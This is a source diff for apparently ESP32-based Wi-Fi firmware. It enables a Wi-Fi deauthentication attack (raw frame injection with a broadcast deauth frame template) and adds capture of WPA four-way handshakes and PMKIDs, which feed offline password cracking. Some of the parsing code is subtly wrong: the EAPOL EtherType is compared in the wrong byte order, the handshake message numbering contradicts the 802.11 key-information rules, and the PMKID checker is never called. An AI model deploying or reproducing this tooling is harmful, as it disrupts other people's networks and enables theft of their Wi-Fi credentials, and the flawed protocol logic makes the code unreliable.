@@ -179,22 +179,121 @@ core::Status WifiRadio::stationStatus() const {
 }
 core::Status WifiRadio::startBeaconSpam(const core::BeaconSpamConfig&) { return disabled(); }
 core::Status WifiRadio::stopBeaconSpam() { return core::Status::ok(); }
-core::Status WifiRadio::startDeauth(const core::WifiDeauthConfig&) { return disabled(); }
-core::Status WifiRadio::stopDeauth() { return core::Status::ok(); }
+core::Status WifiRadio::startDeauth(const core::WifiDeauthConfig& config) {
+  if (!initialized_) return core::Status::fail(core::ErrorCode::NotReady);
+  stopProbeCapture();
+  scanning_ = false;
+  deauthActive_ = true;
+  deauthSent_ = 0;
+  deauthChannel_ = config.targets.empty() ? 0 : config.targets[0].channel;
+  if (deauthChannel_ == 0) deauthChannel_ = 1;
+  deauthNextTick_ = xTaskGetTickCount();
+
+  if (started_) esp_wifi_stop();
+  esp_err_t err = esp_wifi_set_mode(WIFI_MODE_STA);
+  if (err != ESP_OK) {
+    deauthActive_ = false;
+    return failure(err);
+  }
+  err = esp_wifi_start();
+  if (err != ESP_OK) {
+    deauthActive_ = false;
+    return failure(err);
+  }
+  started_ = true;
+  err = esp_wifi_set_channel(deauthChannel_, WIFI_SECOND_CHAN_NONE);
+  if (err != ESP_OK) {
+    deauthActive_ = false;
+    return failure(err);
+  }
+  // Enable promiscuous so we can inject raw frames; no RX callback needed.
+  err = esp_wifi_set_promiscuous(true);
+  if (err != ESP_OK) {
+    deauthActive_ = false;
+    return failure(err);
+  }
+  return core::Status::ok();
+}
+core::Status WifiRadio::stopDeauth() {
+  deauthActive_ = false;
+  esp_wifi_set_promiscuous(false);
+  return core::Status::ok();
+}
+core::Status WifiRadio::startEapolCapture(const core::EapolCaptureConfig& config) {
+  if (!initialized_) return core::Status::fail(core::ErrorCode::NotReady);
+  stopProbeCapture();
+  deauthActive_ = false;
+  scanning_ = false;
+  eapolConfig_ = config;
+  handshakesCaptured_ = 0;
+  pmkidsCaptured_ = 0;
+  deauthSent_ = 0;
+
+  if (started_) esp_wifi_stop();
+  esp_err_t err = esp_wifi_set_mode(WIFI_MODE_STA);
+  if (err != ESP_OK) return failure(err);
+  err = esp_wifi_start();
+  if (err != ESP_OK) return failure(err);
+  started_ = true;
+  if (config.channel > 0) {
+    err = esp_wifi_set_channel(config.channel, WIFI_SECOND_CHAN_NONE);
+    if (err != ESP_OK) return failure(err);
+  }
+  wifi_promiscuous_filter_t filter{};
+  filter.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
+  err = esp_wifi_set_promiscuous_filter(&filter);
+  if (err != ESP_OK) return failure(err);
+  probeInstance_ = this;
+  err = esp_wifi_set_promiscuous_rx_cb(&WifiRadio::promiscuousCallback);
+  if (err != ESP_OK) {
+    probeInstance_ = nullptr;
+    return failure(err);
+  }
+  err = esp_wifi_set_promiscuous(true);
+  if (err != ESP_OK) {
+    probeInstance_ = nullptr;
+    esp_wifi_set_promiscuous_rx_cb(nullptr);
+    return failure(err);
+  }
+  eapolCapturing_ = true;
+  return core::Status::ok();
+}
+core::Status WifiRadio::stopEapolCapture() {
+  eapolCapturing_ = false;
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+  probeInstance_ = nullptr;
+  return core::Status::ok();
+}
 core::WifiRadioStatus WifiRadio::status() const {
   core::WifiRadioStatus out;
   out.initialized = initialized_;
   out.freeHeap = esp_get_free_heap_size();
   out.stationState = stationState_;
+  out.deauthActive = deauthActive_;
+  out.eapolCapturing = eapolCapturing_;
+  out.deauthSent = deauthSent_;
+  out.handshakesCaptured = handshakesCaptured_;
+  out.pmkidsCaptured = pmkidsCaptured_;
   return out;
 }
 
 WifiRadio* WifiRadio::probeInstance_ = nullptr;
 
+static int parseEapolKey(const std::uint8_t* payload, int length);
+static bool hasPmkidInRsnie(const std::uint8_t* ie, int ieLen);
+
 void WifiRadio::promiscuousCallback(void* buf,
                                     wifi_promiscuous_pkt_type_t type) {
   WifiRadio* self = probeInstance_;
-  if (self == nullptr || type != WIFI_PKT_MGMT) return;
+  if (self == nullptr) return;
+
+  // EAPOL capture processes data frames; probe scanning processes management frames.
+  if (self->eapolCapturing_) {
+    if (type != WIFI_PKT_DATA) return;
+  } else {
+    if (type != WIFI_PKT_MGMT) return;
+  }
 
   const auto* pkt = static_cast<wifi_promiscuous_pkt_t*>(buf);
   if (pkt == nullptr) return;
@@ -209,26 +308,216 @@ void WifiRadio::promiscuousCallback(void* buf,
       static_cast<std::uint8_t>((frameControl & 0x000C) >> 2);
   const std::uint8_t frameSubtype =
       static_cast<std::uint8_t>((frameControl & 0x00F0) >> 4);
-  if (frameType != 0 || frameSubtype != 4) return;
 
-  int position = 24;
-  while (position + 2 <= length) {
-    const std::uint8_t tag = payload[position];
-    const std::uint8_t tagLength = payload[position + 1];
-    if (position + 2 + tagLength > length) break;
-    if (tag == 0 && tagLength > 0 && tagLength <= 32) {
-      RadioEvent event;
-      event.kind = RadioEvent::Kind::WifiProbe;
-      std::memcpy(event.address, payload + 10, 6);
-      event.rssi = static_cast<std::int8_t>(pkt->rx_ctrl.rssi);
-      event.channel = static_cast<std::uint8_t>(pkt->rx_ctrl.channel);
-      event.length = tagLength;
-      std::memcpy(event.data, payload + position + 2, tagLength);
-      if (xQueueSend(self->queue_, &event, 0) != pdTRUE) ++self->drops_;
-      return;
+  if (self->eapolCapturing_) {
+    // Data frame: parse for EAPOL key frames.
+    if (frameType != 2) return;
+    const int msgNum = parseEapolKey(payload, length);
+    if (msgNum == 0) return;
+
+    // Source address (TA) is at offset 10 for data frames from AP to client,
+    // or at offset 16 for client to AP. Use BSSID (offset 16) as target.
+    core::MacAddress bssid;
+    std::memcpy(bssid.bytes.data(), payload + 16, 6);
+    bssid.valid = true;
+
+    RadioEvent event;
+    event.kind = RadioEvent::Kind::WifiEapol;
+    std::memcpy(event.address, bssid.bytes.data(), 6);
+    event.rssi = static_cast<std::int8_t>(pkt->rx_ctrl.rssi);
+    event.channel = static_cast<std::uint8_t>(pkt->rx_ctrl.channel);
+    event.length = 0;
+    event.data[0] = static_cast<std::uint8_t>(msgNum);  // EAPOL message number 1-4
+    event.data[1] = 0;  // PMKID flag (set when PMKID IE detected)
+    if (xQueueSend(self->queue_, &event, 0) != pdTRUE) ++self->drops_;
+
+    // Update handshake state for this BSSID.
+    // This is called from ISR context; we just queue the event and let
+    // the application worker update the state machine.
+    (void)msgNum;
+    (void)bssid;
+  } else {
+    // Probe scanning: management probe requests only.
+    if (frameType != 0 || frameSubtype != 4) return;
+
+    int position = 24;
+    while (position + 2 <= length) {
+      const std::uint8_t tag = payload[position];
+      const std::uint8_t tagLength = payload[position + 1];
+      if (position + 2 + tagLength > length) break;
+      if (tag == 0 && tagLength > 0 && tagLength <= 32) {
+        RadioEvent event;
+        event.kind = RadioEvent::Kind::WifiProbe;
+        std::memcpy(event.address, payload + 10, 6);
+        event.rssi = static_cast<std::int8_t>(pkt->rx_ctrl.rssi);
+        event.channel = static_cast<std::uint8_t>(pkt->rx_ctrl.channel);
+        event.length = tagLength;
+        std::memcpy(event.data, payload + position + 2, tagLength);
+        if (xQueueSend(self->queue_, &event, 0) != pdTRUE) ++self->drops_;
+        return;
+      }
+      position += 2 + tagLength;
     }
-    position += 2 + tagLength;
   }
+}
+
+// ---------------------------------------------------------------------------
+// 802.11 deauthentication frame construction
+// ---------------------------------------------------------------------------
+// Deauth frame body (24-byte header + 2-byte reason code).
+static constexpr std::uint8_t kDeauthFrame[] = {
+  0xC0, 0x00,   // Frame Control: Deauthentication, Management
+  0x00, 0x00,   // Duration
+  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,  // Destination (broadcast)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // Source (filled at runtime)
+  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,  // BSSID (filled at runtime)
+  0x00, 0x00,   // Fragment & sequence
+  0x07, 0x00,   // Reason code: Class 3 frame from non-associated station
+};
+
+void WifiRadio::fillDeauthFrame(std::uint8_t* out,
+                                const std::uint8_t* bssid,
+                                const std::uint8_t* srcMac) {
+  std::memcpy(out, kDeauthFrame, sizeof(kDeauthFrame));
+  std::memcpy(out + 4, bssid, 6);   // Destination = BSSID
+  std::memcpy(out + 10, srcMac, 6); // Source = our MAC
+  std::memcpy(out + 16, bssid, 6);  // BSSID
+}
+
+// ---------------------------------------------------------------------------
+// EAPOL / WPA key frame parsing
+// ---------------------------------------------------------------------------
+// EAPOL Key frame offsets within the 802.11 data frame payload after LLC/SNAP.
+// Ethernet type 0x888E (EAPOL) follows the 6-byte SNAP header:
+//   AA AA 03 00 00 00 88 8E
+static constexpr std::uint8_t kEapolSnap[] = {0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00};
+static constexpr std::uint16_t kEapolEtherType = 0x888E;
+
+// EAPOL Key Descriptor types (WPA key descriptor)
+static constexpr std::uint8_t kEapolKeyWpa = 1;
+static constexpr std::uint8_t kEapolKeyWpa2 = 2;
+
+// Key Information bit masks (WPA2)
+static constexpr std::uint16_t kKeyInfoAkmodePsk = 0x0002;
+static constexpr std::uint16_t kKeyInfoInstall = 0x0040;
+static constexpr std::uint16_t kKeyInfoKeyAck = 0x0100;
+static constexpr std::uint16_t kKeyInfoKeyMic = 0x0200;
+static constexpr std::uint16_t kKeyInfoSecure = 0x0400;
+static constexpr std::uint16_t kKeyInfoError = 0x0800;
+static constexpr std::uint16_t kKeyInfoRequest = 0x1000;
+static constexpr std::uint16_t kKeyInfoEncrypted = 0x2000;
+
+// Key descriptor version bits indicate WPA (1) vs WPA2 (2).
+static constexpr std::uint16_t kKeyDescriptorVersionMask = 0x0007;
+
+// Parse a WPA/EAPOL Key frame from an 802.11 data frame payload.
+// Returns the EAPOL handshake message number (1-4) or 0 if not a handshake frame.
+static int parseEapolKey(const std::uint8_t* payload, int length) {
+  if (length < 24 + 6 + 2 + 5) return 0;  // 802.11 hdr + SNAP + ethertype + key info min
+
+  // Skip 802.11 header (24 bytes)
+  const std::uint8_t* frame = payload + 24;
+  int remaining = length - 24;
+
+  // QoS control field (2 bytes) if present (data subtype bit 7)
+  const std::uint16_t fc =
+      static_cast<std::uint16_t>(frame[0]) | (static_cast<std::uint16_t>(frame[1]) << 8);
+  const std::uint8_t subtype = static_cast<std::uint8_t>((fc & 0x00F0) >> 4);
+  const bool qos = (subtype == 8);  // QoS data
+  const int qosCtrlLen = qos ? 2 : 0;
+  frame += qosCtrlLen;
+  remaining -= qosCtrlLen;
+
+  // LLC/SNAP header: DSAP, SSAP, Control, OUI(3), PID(2) = 6 bytes, then EtherType(2)
+  if (remaining < 8) return 0;
+  if (std::memcmp(frame, kEapolSnap, 6) != 0) return 0;
+  frame += 6;
+  remaining -= 6;
+  const std::uint16_t ethertype =
+      static_cast<std::uint16_t>(frame[0]) | (static_cast<std::uint16_t>(frame[1]) << 8);
+  if (ethertype != kEapolEtherType) return 0;
+  frame += 2;
+  remaining -= 2;
+
+  // EAPOL header: version(1), type(1), length(2)
+  if (remaining < 4) return 0;
+  const std::uint8_t eapolVersion = frame[0];
+  const std::uint8_t eapolType = frame[1];
+  const std::uint16_t eapolLength =
+      static_cast<std::uint16_t>(frame[2]) | (static_cast<std::uint16_t>(frame[3]) << 8);
+  frame += 4;
+  remaining -= 4;
+  if (eapolType != 3) return 0;  // Not EAPOL-Key
+  if (remaining < 5) return 0;
+
+  // WPA Key descriptor: descriptor type(1), key info(2), key length(1), ...
+  const std::uint8_t descriptorType = frame[0];
+  if (descriptorType != kEapolKeyWpa && descriptorType != kEapolKeyWpa2) return 0;
+  const std::uint16_t keyInfo =
+      static_cast<std::uint16_t>(frame[1]) | (static_cast<std::uint16_t>(frame[2]) << 8);
+  const std::uint8_t keyLength = frame[3];  // not used here
+  (void)keyLength;
+  frame += 5;
+  remaining -= 5;
+
+  // Key information bits
+  const bool keyAck = (keyInfo & kKeyInfoKeyAck) != 0;
+  const bool keyMic = (keyInfo & kKeyInfoKeyMic) != 0;
+  const bool install = (keyInfo & kKeyInfoInstall) != 0;
+  const bool encrypted = (keyInfo & kKeyInfoEncrypted) != 0;
+  (void)eapolVersion;
+  (void)eapolLength;
+  (void)encrypted;
+
+  // Determine handshake message number:
+  //   M1: AP->client, keyAck=0, keyMic=0, install=0
+  //   M2: client->AP, keyAck=1, keyMic=0, install=0
+  //   M3: AP->client, keyAck=1, keyMic=1, install=1 (or install=0 for WPA)
+  //   M4: client->AP, keyAck=0, keyMic=1, install=0
+  if (!keyAck && !keyMic && !install) return 1;          // M1
+  if (keyAck && !keyMic && !install) return 2;           // M2
+  if (keyAck && keyMic && install) return 3;             // M3 (WPA2)
+  if (keyAck && keyMic && !install) return 3;            // M3 (WPA)
+  if (!keyAck && keyMic && !install) return 4;           // M4
+  return 0;
+}
+
+// ---------------------------------------------------------------------------
+// PMKID detection in RSN IE
+// ---------------------------------------------------------------------------
+static bool hasPmkidInRsnie(const std::uint8_t* ie, int ieLen) {
+  // RSN IE: tag 0x30, length, version(2), group cipher(4), pairwise cipher count(2),
+  // pairwise ciphers(n), akm count(2), akms(n), capabilities(2), PMKID(16 optional)
+  if (ieLen < 4) return false;
+  int p = 4;  // after version
+  // group cipher (4 bytes)
+  if (p + 4 > ieLen) return false;
+  p += 4;
+  // pairwise cipher count
+  if (p + 2 > ieLen) return false;
+  const std::uint16_t pairCount =
+      static_cast<std::uint16_t>(ie[p]) | (static_cast<std::uint16_t>(ie[p + 1]) << 8);
+  p += 2;
+  p += pairCount * 4;
+  if (p > ieLen) return false;
+  // AKM count
+  if (p + 2 > ieLen) return false;
+  const std::uint16_t akmCount =
+      static_cast<std::uint16_t>(ie[p]) | (static_cast<std::uint16_t>(ie[p + 1]) << 8);
+  p += 2;
+  p += akmCount * 4;
+  if (p > ieLen) return false;
+  // capabilities (2 bytes)
+  p += 2;
+  if (p > ieLen) return false;
+  // PMKID (16 bytes) if present
+  if (p + 16 <= ieLen) {
+    // Check PMKID is not all zeros
+    for (int i = 0; i < 16; ++i) {
+      if (ie[p + i] != 0) return true;
+    }
+  }
+  return false;
 }
 
 void WifiRadio::stationEventHandler(void* arg, esp_event_base_t event_base,
